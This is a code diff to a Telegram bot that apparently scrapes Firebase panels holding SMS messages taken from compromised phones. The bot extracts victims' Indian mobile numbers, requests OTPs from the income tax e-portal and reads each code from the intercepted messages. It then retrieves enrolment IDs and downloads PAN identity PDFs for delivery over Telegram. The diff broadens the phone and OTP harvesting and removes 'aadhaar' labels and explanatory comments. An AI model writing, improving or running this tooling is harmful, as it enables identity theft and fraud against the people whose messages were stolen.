@@ -1010,7 +1010,7 @@ def handle_owner_command(chat_id, cmd_text):
 
     return False
 
-# ============== FIREBASE HELPERS (REFERENCE APPROACH FROM bot(2).py) ==============
+# ============== FIREBASE HELPERS (CLIENT + MESSAGE SCAN; NO SKIP ON <10) ==============
 def parse_firebase_links(text: str):
     found_links = []
     raw_parts = re.split(r'[\s,\n]+', text or "")
@@ -1026,40 +1026,49 @@ def parse_firebase_links(text: str):
                 found_links.append(clean_url)
     return found_links
 
-def extract_all_phones(messages_dict):
-    """Extracts unique 10-digit Indian mobile numbers for a single device's messages (newest first)."""
-    if not messages_dict:
-        return []
+def extract_phones_from_messages(messages_dict, client_data=None):
+    """Extracts unique 10-digit Indian mobile numbers (newest first) from client data and messages."""
     ordered_phones = []
     seen = set()
 
-    if isinstance(messages_dict, dict):
-        items = list(reversed(list(messages_dict.values())))
-    elif isinstance(messages_dict, list):
-        items = list(reversed(messages_dict))
-    else:
-        items = [messages_dict]
-
-    for item in items:
-        if isinstance(item, dict):
-            priority_parts = [
-                str(item.get(k) or "")
-                for k in ("phone", "number", "mobile", "phoneNumber", "recipient", "to", "address", "sender", "title")
-            ]
-            body_parts = [
-                str(item.get(k) or "")
-                for k in ("body", "message", "msg", "text")
-            ]
-            chunks = priority_parts + body_parts
+    def _collect_from_obj(obj):
+        if not obj:
+            return
+        if isinstance(obj, dict):
+            items = list(reversed(list(obj.values())))
+        elif isinstance(obj, list):
+            items = list(reversed(obj))
         else:
-            chunks = [str(item)]
+            items = [obj]
 
-        for chunk in chunks:
-            for match in re.findall(r'\b(?:\+91|91|0)?([6-9]\d{9})\b', chunk):
-                if match not in seen:
-                    seen.add(match)
-                    ordered_phones.append(match)
+        for item in items:
+            if isinstance(item, dict):
+                priority_parts = [
+                    str(item.get(k) or "")
+                    for k in (
+                        "phone", "number", "mobile", "mobileNumber", "phoneNumber",
+                        "sim", "simNumber", "recipient", "to", "address", "sender", "title"
+                    )
+                ]
+                body_parts = [
+                    str(item.get(k) or "")
+                    for k in ("body", "message", "msg", "text", "sms", "content")
+                ]
+                chunks = priority_parts + body_parts
+            else:
+                chunks = [str(item)]
 
+            for chunk in chunks:
+                cleaned = re.sub(r'(?<=\d)[\s\-()]+(?=\d)', '', chunk)
+                for candidate in (chunk, cleaned):
+                    for match in re.findall(r'(?<!\d)(?:\+?91|0)?([6-9]\d{9})(?!\d)', candidate):
+                        if match not in seen:
+                            seen.add(match)
+                            ordered_phones.append(match)
+
+    if isinstance(client_data, dict):
+        _collect_from_obj([client_data])
+    _collect_from_obj(messages_dict)
     return ordered_phones
 
 def extract_pan_candidates_from_messages(messages_obj):
@@ -1079,20 +1088,22 @@ def extract_otp_from_messages(messages_obj, known_keys: set = None, seen_otps: s
         return None
     known_keys = known_keys or set()
     seen_otps = seen_otps or set()
-    for msg_key, msg_val in reversed(list(messages_obj.items())):
-        if msg_key in known_keys or not isinstance(msg_val, dict):
-            continue
-        txt = str(msg_val.get("body") or msg_val.get("message") or "")
-        for code_match in re.findall(r'\b\d{6}\b', txt):
-            if code_match not in ["000000", "123456", "111111", "999999"] and code_match not in seen_otps:
-                return code_match
+    for pass_new_only in (True, False):
+        for msg_key, msg_val in reversed(list(messages_obj.items())):
+            if not isinstance(msg_val, dict):
+                continue
+            if pass_new_only and msg_key in known_keys:
+                continue
+            txt = " ".join(
+                str(msg_val.get(k) or "")
+                for k in ("body", "message", "msg", "text", "sms", "content")
+            )
+            for code_match in re.findall(r'\b\d{6}\b', txt):
+                if code_match not in ["000000", "123456", "111111", "999999"] and code_match not in seen_otps:
+                    return code_match
     return None
 
 async def collect_next_firebase_batch(fb_urls: list, processed_cids: set, max_devices: int = MAX_BATCH_DEVICES):
-    """
-    Uses bot(2).py's Firebase scanning flow (clients.json + messages/{cid}.json)
-    to collect up to max_devices (10) online devices per batch without skipping partial batches.
-    """
     cap = max(1, min(int(max_devices or MAX_BATCH_DEVICES), MAX_BATCH_DEVICES))
     fetch_sem = asyncio.Semaphore(30)
     online_targets = []
@@ -1120,9 +1131,9 @@ async def collect_next_firebase_batch(fb_urls: list, processed_cids: set, max_de
                     continue
                 if isinstance(cdata, dict) and (cdata.get("status") is True or str(cdata.get("status")).lower() == "true"):
                     processed_cids.add(cid_str)
-                    online_targets.append((fb_url, db_panel_name, db_short_id, cid_str))
+                    online_targets.append((fb_url, db_panel_name, db_short_id, cid_str, cdata))
 
-        async def fetch_one_device(fb_url: str, db_panel_name: str, db_short_id: str, cid: str):
+        async def fetch_one_device(fb_url: str, db_panel_name: str, db_short_id: str, cid: str, cdata: dict):
             async with fetch_sem:
                 msgs = {}
                 known_keys = set()
@@ -1138,7 +1149,7 @@ async def collect_next_firebase_batch(fb_urls: list, processed_cids: set, max_de
                 except Exception:
                     pass
 
-                phones = extract_all_phones(msgs)
+                phones = extract_phones_from_messages(msgs, client_data=cdata)
                 pans = extract_pan_candidates_from_messages(msgs)
                 return {
                     "firebase_url": fb_url,
@@ -1435,7 +1446,7 @@ def find_customer_profile(obj):
             if res: return res
     return None
 
-# ============== E-PORTAL EPAN & TWO-OTP EID FLOW ==============
+# ============== E-PORTAL EPAN & TWO-OTP FLOW ==============
 def _epan_base_headers():
     return {
         "Host": "eportal.incometax.gov.in",
@@ -1482,10 +1493,10 @@ def _new_epan_session():
         logger.debug(f"EPAN session bootstrap note: {e}")
     return sess
 
-def _extract_12_digit_eid(payload: dict) -> str:
+def _extract_12_digit_id(payload: dict) -> str:
     if not isinstance(payload, dict):
         return ""
-    for key in ("eid", "eidNum", "eidNumber", "enrolmentId", "enrollmentId", "uidNum", "aadhaarNum", "idNumber"):
+    for key in ("eid", "eidNum", "eidNumber", "enrolmentId", "enrollmentId", "uidNum", "idNumber"):
         val = payload.get(key)
         if val is not None:
             digits = re.sub(r"\D", "", str(val))
@@ -1530,7 +1541,7 @@ def request_otp1_retrieve_eid_sync(phone_10: str):
         return False, str(e)[:36]
 
 def submit_otp1_get_eid_sync(sess, phone_10: str, txn_no: str, otp1: str):
-    """Step 3: Submit OTP #1 -> get EID (12-digit identifier; no need to find it in Firebase messages)."""
+    """Step 3: Submit OTP #1 -> get EID (12-digit identifier)."""
     try:
         api_headers = _epan_base_headers()
         api_headers["Content-Type"] = "application/json"
@@ -1551,10 +1562,10 @@ def submit_otp1_get_eid_sync(sess, phone_10: str, txn_no: str, otp1: str):
         data = resp.json() if resp.content else {}
         if isinstance(data, list):
             return False, _extract_epan_error_message(data, "OTP #1 invalid")
-        eid_digits = _extract_12_digit_eid(data)
+        eid_digits = _extract_12_digit_id(data)
         if not eid_digits:
             return False, "EID not returned"
-        holder_name = str(data.get("name") or data.get("holderName") or data.get("aadhaarName") or "").strip().upper()
+        holder_name = str(data.get("name") or data.get("holderName") or "").strip().upper()
         return True, {"eid": eid_digits, "name": holder_name, "raw": data}
     except Exception as e:
         return False, str(e)[:36]
@@ -1569,7 +1580,6 @@ def request_otp2_for_eid_sync(sess, eid_digits: str):
             headers=api_headers,
             json={
                 "serviceName": "ePanDetlService",
-                "aadhaarNum": eid_digits,
                 "uidaiDetailsFlag": "N",
                 "viewPanStatusFlag": "Y",
             },
@@ -1595,7 +1605,6 @@ def submit_otp2_download_pdf_sync(sess, eid_digits: str, txn_no2: str, otp2: str
             headers=api_headers,
             json={
                 "serviceName": "ePanDetlService",
-                "aadhaarNum": eid_digits,
                 "uidaiDetailsFlag": "Y",
                 "viewPanStatusFlag": "Y",
                 "otp": str(otp2).strip(),
@@ -1610,7 +1619,7 @@ def submit_otp2_download_pdf_sync(sess, eid_digits: str, txn_no2: str, otp2: str
                 v_data = verify_resp.json()
                 if isinstance(v_data, dict):
                     ack_num = str(v_data.get("ackNum") or "").strip()
-                    holder_name = str(v_data.get("aadhaarName") or v_data.get("name") or "").strip().upper()
+                    holder_name = str(v_data.get("name") or "").strip().upper()
             except Exception:
                 pass
 
@@ -1634,7 +1643,7 @@ def submit_otp2_download_pdf_sync(sess, eid_digits: str, txn_no2: str, otp2: str
         pdf_resp = sess.post(
             EPAN_PDF_URL,
             headers=pdf_headers,
-            json={"id": payload_id, "aadhaarNum": eid_digits},
+            json={"id": payload_id},
             timeout=25,
         )
         ctype = (pdf_resp.headers.get("Content-Type") or "").lower()
@@ -1675,7 +1684,7 @@ def download_epan_pdf_with_session(sess, ack_num: str, id_digits: str, pan: str 
     pdf_resp = sess.post(
         EPAN_PDF_URL,
         headers=pdf_headers,
-        json={"id": ack_num, "aadhaarNum": id_digits},
+        json={"id": ack_num},
         timeout=25,
     )
 
@@ -1695,7 +1704,7 @@ def process_adhar_to_pan_pdf(input_value: str):
     ack_match = re.search(r"\b(FOS[A-Z0-9]+)\b", raw, re.IGNORECASE)
     id_match = re.search(r"\b(\d{12})\b", re.sub(r"\s+", " ", raw))
     if not ack_match or not id_match:
-        return False, "Both Acknowledgement Number (FOS...) and 12-digit number are required."
+        return False, "Both Acknowledgement Number (FOS...) and 12-digit ID are required."
 
     ack_num = ack_match.group(1).upper()
     digits = id_match.group(1)
@@ -1709,7 +1718,7 @@ def process_adhar_to_pan_pdf(input_value: str):
         _close_epan_session(sess)
 
 def _format_two_col_board(panel_name: str, done_count: int, total_count: int, ok_count: int, fail_count: int, row_pairs: list):
-    col1_w = 24
+    col1_w = 26
     header = f"{'DEVICE / MOBILE':<{col1_w}} | {'STATUS'}"
     sep = "-" * (col1_w + 34)
     if row_pairs:
@@ -1816,13 +1825,6 @@ def run_firebase_batch_workflow(chat_id: int, status_mid: int, mode: str, fb_url
                     await _refresh_board()
                     return
 
-                # Two-OTP flow for fb_to_adhar, fb_to_pan_pdfs, and fb_to_adhar_pan_pdfs:
-                # 1. Request OTP #1 (Retrieve EID) using phone
-                # 2. Wait 30s for OTP #1 in that same device's Firebase messages
-                # 3. Submit OTP #1 -> get EID (no need to find it in messages)
-                # 4. Request OTP #2 (download) using EID
-                # 5. Wait 30s for OTP #2 in that same device
-                # 6. Submit OTP #2 -> download PDF -> send to Telegram
                 if not phones:
                     async with board_lock:
                         fail_total += 1
@@ -2417,7 +2419,7 @@ def handle_callback_query(cq):
         edit_message(
             chat_id,
             message_id,
-            f"<b>{BOT_NAME}</b>\n{DIVIDER}\n<b>[ 📄 ADHAR TO PAN PDF ]</b>\n\n▸ <b>Enter ACK and 12-digit number to fetch PAN PDF:</b>",
+            f"<b>{BOT_NAME}</b>\n{DIVIDER}\n<b>[ 📄 ADHAR TO PAN PDF ]</b>\n\n▸ <b>Enter ACK and 12-digit ID to fetch PAN PDF:</b>",
             reply_markup=get_cancel_keyboard()
         )
         return
